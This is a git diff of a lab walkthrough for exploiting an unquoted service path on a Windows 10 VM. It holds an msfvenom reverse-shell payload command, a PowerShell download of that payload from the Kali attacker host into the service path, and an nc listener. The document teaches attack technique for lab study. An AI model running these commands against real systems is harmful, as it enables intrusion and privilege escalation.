@@ -37,11 +37,7 @@ _Insert step about enabling remote shutdowns._
 ## Exploitation Steps
 _Reorder Exploitation steps, the attacker needs to find out what the next folder is after the one with user write access to know what to name the payload_
 
-On the Kali attacker VM, open a console as root, navigate to the directory "/var/www/html" and run the command:
-
-`msfvenom -p windows/x64/shell_reverse_tcp LHOST=(Kali VM's IP address) LPORT=1337 -f exe -o Wise.exe`
-
-This will create the revers shell payload to be placed in the Unquoted Service Path. Next SSH into the windows box using the pre-cracked gandalf user credentials:
+On the Kali attacker VM, open a console and SSH into the windows box using the pre-cracked gandalf user credentials:
 
 `ssh gandalf@(Windows 10 IP)`
 
@@ -65,11 +61,25 @@ Keep adding on the next folder and running the command again until it returns:
 
 `BUILTIN\Users:(W)`
 
-Now that the write access folder has been located, download the reverse shell payload from the kali server using the command:
+Now that the write access folder has been located, check what the contents of the folder are with the command:
+
+`dir "C:\Program Files (x86)\Wise`
+
+This should return with the contents of the _"\Wise"_ folder which should be another folder _"\Wise Care 365"_
+
+In order for the unquoted service path to execute our payload, the payload will need to be called Wise.exe because it will check for the _"\Wise Care 365"_ folder but then find Wise the executable first and run it.
+
+Open a new Kali console as root, navigate to the directory "/var/www/html" and run the command:
+
+`msfvenom -p windows/x64/shell_reverse_tcp LHOST=(Kali VM's IP address) LPORT=1337 -f exe -o Wise.exe`
+
+This will create the reverse shell payload to be placed in the Unquoted Service Path. 
+
+Next, go back to the SSHd console and download the reverse shell payload from the kali server using the command:
 
 `powershell -c "(new-object System.Net.WebClient).DownloadFile('http://(Kali Box's IP Address)/Wise.exe','C:\Program Files (x86)\Wise\Wise.exe')"`
 
-Open a second console on the Kali box, and run the command:
+Then, back on the root console that was used to create the payload, run the command:
 
 `nc -nvlp 1337`
 
